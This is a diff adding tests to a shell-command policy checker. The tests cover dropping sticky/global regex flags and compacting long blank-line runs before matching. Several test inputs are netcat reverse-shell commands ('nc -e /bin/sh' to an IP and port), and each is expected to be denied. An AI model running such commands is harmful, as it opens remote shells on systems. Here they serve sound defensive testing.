@@ -115,7 +115,25 @@ for (const mode of ["strict", "balanced"]) {
   write([{ id: "nmap", pattern: "nmap", reason: "x" }]);
   report.check("a matched allow token is cut out, the rest is judged", evalIn("nmap 10.0.0.1"), "allow");
   report.check("…and a deny in the rest still wins", evalIn("nmap 10.0.0.1 && nc -e /bin/sh h 1").startsWith("deny|"), true);
+  // A `y` (sticky) or `g` flag would make the rule stateful or anchor it at
+  // lastIndex: dropped, the rule matches anywhere (Pi's guard 16).
+  write([]);
+  writeFileSync(
+    join(s, "policies/unsafe-tool-patterns.json"),
+    JSON.stringify([{ id: "probe-sticky", pattern: "probe-tool", flags: "giy", reason: "x" }]),
+  );
+  report.check("a rule's g/y flags are dropped (matches past index 0)", evalIn("ls && probe-tool x").startsWith("deny|probe-sticky|"), true);
   cleanup(s);
+}
+// Blank runs and blank-line runs are compacted before matching (Pi's guard
+// 16): thousands of blank lines no longer slow the quadratic rules down, and
+// the verdict is the same.
+{
+  const blankLines = "echo a" + "\n \t\n".repeat(8000) + "nc -e /bin/sh 1.2.3.4 4444";
+  const started = Date.now();
+  report.check("blank-line runs: the rule after them still matches", evaluate(blankLines).startsWith("deny|"), true);
+  report.check("blank-line runs: evaluated in under 5 s", Date.now() - started < 5000, true);
+  report.check("blank runs: `nc -e    /bin/sh` still matches", evaluate("nc   -e    /bin/sh 1.2.3.4 4444").startsWith("deny|"), true);
 }
 
 // Rules rewritten into the backtracking-free form (^(?=(?<g1>.*?A))\k<g1>…,
